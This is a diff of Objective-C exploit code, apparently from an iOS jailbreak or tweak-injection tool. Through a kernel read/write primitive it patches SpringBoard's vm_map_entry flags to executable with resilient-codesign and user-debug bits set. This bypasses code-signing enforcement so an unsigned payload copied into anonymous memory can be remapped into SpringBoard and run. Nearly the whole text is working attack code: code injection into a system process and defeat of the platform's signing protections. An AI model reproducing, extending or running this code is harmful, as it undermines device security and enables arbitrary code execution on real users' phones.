@@ -4119,7 +4119,7 @@ static uint64_t EPBypassCredLabel(TCKernel *kernel, uint64_t proc) {
     return EPIsKernelPointer(lab) ? lab : 0;
 }
 
-static uint32_t EPReadBE32(const uint8_t *p) {
+__attribute__((unused)) static uint32_t EPReadBE32(const uint8_t *p) {
     return ((uint32_t)p[0] << 24) | ((uint32_t)p[1] << 16) |
            ((uint32_t)p[2] << 8) | (uint32_t)p[3];
 }
@@ -4127,7 +4127,7 @@ static uint32_t EPReadBE32(const uint8_t *p) {
 /* Read the embedded SuperBlob's first CodeDirectory flags, the CMS slot
  * (type 0x10000) magic/length, and the LC_CODE_SIGNATURE range straight out
  * of the Mach-O file. */
-static void EPInspectMachOSig(NSString *path, uint32_t *flagsOut,
+__attribute__((unused)) static void EPInspectMachOSig(NSString *path, uint32_t *flagsOut,
                               uint32_t *cmsLenOut, uint32_t *cmsMagicOut,
                               uint32_t *sigOffOut, uint32_t *sigSizeOut) {
     uint32_t flags = 0xffffffffu, cmsLen = 0, cmsMagic = 0;
@@ -4196,7 +4196,7 @@ static void EPInspectMachOSig(NSString *path, uint32_t *flagsOut,
 }
 
 /* Read the msgbuf delta since pre as a printable string (no logging). */
-static NSString *EPMsgbufDeltaText(TCKernel *kernel, EPMsgbuf pre) {
+__attribute__((unused)) static NSString *EPMsgbufDeltaText(TCKernel *kernel, EPMsgbuf pre) {
     EPMsgbuf post = EPMsgbufSnapshot(kernel);
     uint32_t delta = 0;
     if (pre.ok && post.ok && pre.size == post.size && pre.size > 0)
@@ -4231,7 +4231,7 @@ typedef enum {
  * select it when it is CS_ADHOC and either maps RX or has a valid cs_blob
  * (LV refusal with a reason other than "no cdhash") with an R-only mapping
  * kept alive for the KRW source-entry patch + mach_vm_remap path. */
-static EPAdhocKind EPProbeAdhocPath(TCKernel *kernel, NSString *path,
+__attribute__((unused)) static EPAdhocKind EPProbeAdhocPath(TCKernel *kernel, NSString *path,
                                     NSString *tag, BOOL allowSelect,
                                     uint64_t *outAddr) {
     uint32_t sigFlags = 0xffffffffu, cmsLen = 0, cmsMagic = 0;
@@ -4331,100 +4331,6 @@ static EPAdhocKind EPProbeAdhocPath(TCKernel *kernel, NSString *path,
     return EPAdhocKindNone;
 }
 
-/* Anonymous executable probe: allocate RW anonymous memory in SpringBoard,
- * write a tiny stub, patch its vm_map_entry via KRW to RX + vme_resilient_codesign
- * (fault_info.cs_bypass=TRUE) + vme_xnu_user_debug (pmap_enter option
- * PMAP_OPTIONS_XNU_USER_DEBUG because the object is not code_signed; SPTM allows
- * RX on XNU_USER_DEBUG frames), then invoke it through the Duo session. */
-static BOOL EPTryAnonDebugExec(TCKernel *kernel, uint64_t sbMap,
-                               NSString **summary, NSError **error) {
-    NSError *e = nil;
-    uint64_t mmapArgs[8] = {0, 0x4000, 3 /* RW */, 0x1002 /* PRIVATE|ANON */,
-        (uint64_t)-1, 0, 0, 0};
-    uint64_t mapAddr = 0;
-    BOOL mapOK = krw_duo_general_call_name("mmap", mmapArgs, &mapAddr, &e);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPANON mmap RW ok=%d addr=0x%llx err=%@", mapOK,
-        (unsigned long long)mapAddr, e.localizedDescription ?: @"none"]);
-    if (!mapOK || !mapAddr || mapAddr > 0x00007fffffffffffULL) {
-        if (error) *error = EPError(62, @"anon mmap failed");
-        return NO;
-    }
-    static const uint32_t kStub[2] = {
-        0x528266E0u, /* mov w0, #0x1337 */
-        0xD65F03C0u, /* ret */
-    };
-    BOOL wrote = krw_duo_general_write(mapAddr, kStub, sizeof(kStub), &e);
-    uint32_t back[2] = {0};
-    BOOL readOK = krw_duo_general_read(mapAddr, back, sizeof(back), &e);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPANON stub wrote=%d readOK=%d back=0x%08x%08x",
-        wrote, readOK, back[0], back[1]]);
-    if (!wrote) {
-        if (error) *error = EPError(63, @"anon stub write failed");
-        return NO;
-    }
-    uint64_t entry = 0;
-    uint32_t flags = 0, scanned = 0;
-    BOOL found = EPFindEntry(kernel, sbMap, mapAddr & ~0x3fffULL, &entry,
-                             &flags, &scanned);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPANON entry found=%d entry=0x%llx scanned=%u flags=0x%08x %@",
-        found, (unsigned long long)entry, scanned, flags,
-        EPDescribeFlags(flags)]);
-    if (!found) {
-        if (error) *error = EPError(64, @"anon entry not found");
-        return NO;
-    }
-    uint64_t oldWord = 0;
-    (void)EPRead(kernel, entry + EPEntryFlagsOffset, &oldWord, 8);
-    uint32_t oldF = (uint32_t)oldWord;
-    uint32_t newF = (oldF & ~(uint32_t)(EPFlagProtMask |
-                                        EPFlagMaxProtMask)) |
-        (5u << EPFlagProtShift) | (7u << EPFlagMaxProtShift) |
-        EPFlagCSMAssociated | EPFlagResilientCodesign | EPFlagXNUUserDebug;
-    uint64_t newWord = (oldWord & 0xffffffff00000000ULL) | (uint64_t)newF;
-    BOOL patched = NO;
-    if (newWord != oldWord) {
-        if (newWord > oldWord) {
-            patched = [kernel kmax64:entry + EPEntryFlagsOffset value:newWord];
-        } else {
-            patched = [kernel write64:entry + EPEntryFlagsOffset
-                                value:newWord observed:NO];
-        }
-    } else {
-        patched = YES;
-    }
-    uint64_t backWord = 0;
-    (void)EPRead(kernel, entry + EPEntryFlagsOffset, &backWord, 8);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPANON patch entry=0x%llx ok=%d old=0x%x new=0x%x back=0x%x %@",
-        (unsigned long long)entry, patched, oldF, newF, (uint32_t)backWord,
-        EPDescribeFlags((uint32_t)backWord)]);
-    if (!patched) {
-        if (error) *error = EPError(65, @"anon entry patch failed");
-        return NO;
-    }
-    uint64_t result = 0;
-    NSError *cErr = nil;
-    EPMsgbuf mbCall = EPMsgbufSnapshot(kernel);
-    BOOL callOK = krw_duo_general_call_address(mapAddr, NULL, &result, &cErr);
-    EPLogMsgbufDelta(kernel, mbCall, @"EPANON_CALL");
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPANON call ok=%d result=0x%llx err=%@",
-        callOK, (unsigned long long)result,
-        cErr.localizedDescription ?: @"none"]);
-    if (callOK && (uint32_t)result == 0x1337u) {
-        if (summary) *summary = [NSString stringWithFormat:
-            @"anon-debug-exec addr=0x%llx entry=0x%llx flags=0x%08x marker=0x%llx",
-            (unsigned long long)mapAddr, (unsigned long long)entry,
-            (uint32_t)backWord, (unsigned long long)result];
-        return YES;
-    }
-    if (error) *error = EPError(66, @"anon debug exec failed");
-    return NO;
-}
-
 /* Cross-task executable remap test: remap TweakCoreHook.dylib's __TEXT
  * segment from Hvrizxn into SpringBoard via mach_vm_remap (no file_check_mmap
  * / F_CHECK_LV hook in this path). Requires a task port for Hvrizxn obtained
@@ -4448,19 +4354,6 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     if (!task || !map) {
         if (error) *error = EPError(41, @"target task/map unavailable");
         return NO;
-    }
-    {
-        NSError *anonErr = nil;
-        NSString *anonSummary = nil;
-        BOOL anonOK = EPTryAnonDebugExec(kernel, map, &anonSummary, &anonErr);
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPANON %@: %@", anonOK ? @"PASS" : @"FAIL",
-            anonOK ? (anonSummary ?: @"") :
-                (anonErr.localizedDescription ?: @"unknown")]);
-        if (anonOK) {
-            if (summary) *summary = anonSummary;
-            return YES;
-        }
     }
     NSString *hookPath = [NSBundle.mainBundle.resourcePath
         stringByAppendingPathComponent:@"TweakCoreShims/TweakCoreHook.dylib"];
@@ -4527,110 +4420,36 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
         return NO;
     }
 
-    BOOL epAdhocSource = NO;
+    BOOL epAdhocSource = NO;   /* dev-signed remap route disabled: AMFI CT policy */
     BOOL epAdhocReadOnly = NO;
+    BOOL epAnonDebug = NO;
     {
-        NSString *resDir = NSBundle.mainBundle.resourcePath;
-        /* Control: the bundle's own CMS-signed shim (same Team ID as Hvrizxn).
-         * Confirms mappings from the bundle path are accepted; never selected. */
-        uint64_t ctrlAddr = 0;
-        EPAdhocKind ctrlK = EPProbeAdhocPath(kernel,
-            [resDir stringByAppendingPathComponent:@"TweakCoreShims/TweakCoreHook.dylib"],
-            @"bundle_ctrl", NO, &ctrlAddr);
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPADHOC bundle_ctrl result=%ld", (long)ctrlK]);
-
-        NSArray<NSString *> *resNames = @[
-            @"adhoc_b2.dat", @"adhoc_b4.dat",
-            @"adhoc_b2.dylib", @"adhoc_b4.dylib",
-        ];
-        for (NSString *nm in resNames) {
-            NSString *p = [resDir stringByAppendingPathComponent:nm];
-            if (![[NSFileManager defaultManager] fileExistsAtPath:p]) {
-                TCTweakCoreWatcherLog([NSString stringWithFormat:
-                    @"EPADHOC res %@ missing", nm]);
-                continue;
-            }
-            uint64_t addr = 0;
-            EPAdhocKind k = EPProbeAdhocPath(kernel, p, nm, YES, &addr);
-            if (k == EPAdhocKindRX || k == EPAdhocKindValidRO) {
-                alignedSrc = addr;
-                mapSize = 0x8000;
-                funcOff = 0x4000;
-                epAdhocSource = YES;
-                epAdhocReadOnly = (k == EPAdhocKindValidRO);
-                TCTweakCoreWatcherLog([NSString stringWithFormat:
-                    @"EPADHOC selected_bundle=%@ kind=%ld addr=0x%llx",
-                    nm, (long)k, (unsigned long long)addr]);
-                break;
-            }
-        }
-        if (!epAdhocSource) {
-            /* Try writing a fresh ad-hoc dylib into the app bundle at runtime
-             * (fresh pid-tagged name avoids cached vnode state). */
-            NSString *docDir = [NSHomeDirectory()
-                stringByAppendingPathComponent:@"Documents"];
-            NSArray<NSString *> *writeDirs = @[
-                resDir,
-                [resDir stringByAppendingPathComponent:@"TweakCoreShims"],
-            ];
-            NSArray<NSString *> *srcNames = @[
-                @"adhoc_v2.dylib", @"adhoc_v4.dylib",
-            ];
-            for (NSString *dstDir in writeDirs) {
-                for (NSString *srcName in srcNames) {
-                    NSString *src = [docDir stringByAppendingPathComponent:srcName];
-                    NSData *data = [NSData dataWithContentsOfFile:src];
-                    if (!data.length) continue;
-                    NSString *dst = [dstDir stringByAppendingPathComponent:
-                        [NSString stringWithFormat:@"adhoc_live_%d_%@",
-                         (int)getpid(), srcName]];
-                    EPMsgbuf mbW = EPMsgbufSnapshot(kernel);
-                    errno = 0;
-                    int wfd = open(dst.fileSystemRepresentation,
-                        O_WRONLY | O_CREAT | O_TRUNC, 0644);
-                    int werr = errno;
-                    BOOL wok = NO;
-                    if (wfd >= 0) {
-                        wok = write(wfd, data.bytes, data.length) ==
-                              (ssize_t)data.length;
-                        close(wfd);
-                    }
-                    EPLogMsgbufDelta(kernel, mbW,
-                        [NSString stringWithFormat:@"ADHOC_BWRITE_%@", srcName]);
-                    TCTweakCoreWatcherLog([NSString stringWithFormat:
-                        @"EPADHOC bwrite src=%@ dst=%@ openErr=%d wok=%d",
-                        srcName, dst, werr, wok]);
-                    if (wfd >= 0 && wok) {
-                        uint64_t addr = 0;
-                        NSString *tag = [NSString stringWithFormat:
-                            @"live_%@", srcName];
-                        EPAdhocKind k = EPProbeAdhocPath(kernel, dst, tag,
-                                                         YES, &addr);
-                        if (k == EPAdhocKindRX || k == EPAdhocKindValidRO) {
-                            alignedSrc = addr;
-                            mapSize = 0x8000;
-                            funcOff = 0x4000;
-                            epAdhocSource = YES;
-                            epAdhocReadOnly = (k == EPAdhocKindValidRO);
-                            TCTweakCoreWatcherLog([NSString stringWithFormat:
-                                @"EPADHOC selected_live=%@ kind=%ld addr=0x%llx",
-                                dst, (long)k, (unsigned long long)addr]);
-                            break;
-                        }
-                    }
-                }
-                if (epAdhocSource) break;
-            }
-        }
-        if (!epAdhocSource) {
-            TCTweakCoreWatcherLog(@"EPADHOC NONE: no bundle ad-hoc candidate usable; aborting before remap");
-            if (error) *error = EPError(58, @"no bundle ad-hoc candidate usable");
+        /* Anonymous shared page: written here in Hvrizxn as XNU_DEFAULT, then
+         * mach_vm_remap()'d into SpringBoard. The target has no PTE for it, so
+         * the first fetch takes a translation fault; with the target entry
+         * patched to RX + vme_resilient_codesign + vme_xnu_user_debug, vm_fault
+         * skips code-signing and pmap_enter()s the anonymous page as
+         * XNU_USER_DEBUG (SPTM permits RX on that frame type). */
+        void *ap = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
+                        MAP_PRIVATE | MAP_ANON, -1, 0);
+        if (ap == MAP_FAILED) {
+            TCTweakCoreWatcherLog(@"EPANONREMAP local anon mmap failed");
+            if (error) *error = EPError(58, @"local anon mmap failed");
             return NO;
         }
+        memcpy(ap, kEPPayload, sizeof(kEPPayload));
+        __builtin___clear_cache((char *)ap, (char *)ap + sizeof(kEPPayload));
+        alignedSrc = (uint64_t)(uintptr_t)ap & ~0x3fffULL;
+        mapSize = 0x4000;
+        funcOff = 0;
+        epAnonDebug = YES;
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPANONREMAP local anon src=0x%llx size=0x%llx payload=0x%08x",
+            (unsigned long long)alignedSrc, (unsigned long long)mapSize,
+            *(const uint32_t *)ap]);
     }
 
-    {
+    if (!epAnonDebug) {
         /* Direct file-backed mapping test in the target: mmap the signed
          * TweakCoreHook.dylib file PROT_READ|PROT_EXEC (bypassing dyld's
          * F_CHECK_LV fcntl) and call TCHookProbeMarker. TXM validates the
@@ -4745,6 +4564,7 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
             }
         }
     }
+    } /* !epAnonDebug */
 
     {
         /* Alternative path: Hvrizxn itself fetches SpringBoard's task port
@@ -5112,10 +4932,12 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
             uint32_t newF = oldF;
             newF = (newF & ~(uint32_t)(EPFlagProtMask | EPFlagMaxProtMask)) |
                 (5u << EPFlagProtShift) | (7u << EPFlagMaxProtShift);
-            newF &= ~(uint32_t)(EPFlagResilientCodesign |
-                EPFlagXNUUserDebug);
-            if (!epAdhocSource) {
-                newF &= ~(uint32_t)EPFlagCSMAssociated;
+            if (!epAnonDebug) {
+                newF &= ~(uint32_t)(EPFlagResilientCodesign |
+                    EPFlagXNUUserDebug);
+                if (!epAdhocSource) {
+                    newF &= ~(uint32_t)EPFlagCSMAssociated;
+                }
             }
             uint64_t newWord = (oldWord & 0xffffffff00000000ULL) |
                 (uint64_t)newF;
@@ -5134,9 +4956,10 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
             uint64_t backWord = 0;
             (void)EPRead(kernel, mEntry + EPEntryFlagsOffset, &backWord, 8);
             TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"EPVMEXEC patch entry=0x%llx adhoc=%d old=0x%x new=0x%x wrote=%d back=0x%x",
-                (unsigned long long)mEntry, epAdhocSource, oldF, newF, wrote,
-                (uint32_t)backWord]);
+                @"EPVMEXEC patch entry=0x%llx adhoc=%d anon=%d old=0x%x new=0x%x wrote=%d back=0x%x %@",
+                (unsigned long long)mEntry, epAdhocSource, epAnonDebug,
+                oldF, newF, wrote, (uint32_t)backWord,
+                EPDescribeFlags((uint32_t)backWord)]);
             uint64_t vmRet = 0;
             NSError *vmErr = nil;
             EPMsgbuf mbVm = EPMsgbufSnapshot(kernel);
@@ -5148,11 +4971,13 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
                 (unsigned long long)mAddr, vmCallOK,
                 (unsigned long long)vmRet,
                 vmErr.localizedDescription ?: @"none"]);
-            if (vmCallOK && (uint32_t)vmRet == 0x5151u) {
+            uint32_t wantRet = epAnonDebug ? 0x1337u : 0x5151u;
+            if (vmCallOK && (uint32_t)vmRet == wantRet) {
                 if (summary) *summary = [NSString stringWithFormat:
-                    @"vmexec marker=0x%llx addr=0x%llx entry=0x%llx flags=0x%08x",
+                    @"vmexec marker=0x%llx addr=0x%llx entry=0x%llx flags=0x%08x anon=%d",
                     (unsigned long long)vmRet, (unsigned long long)mAddr,
-                    (unsigned long long)mEntry, (uint32_t)backWord];
+                    (unsigned long long)mEntry, (uint32_t)backWord,
+                    epAnonDebug];
                 return YES;
             }
         }
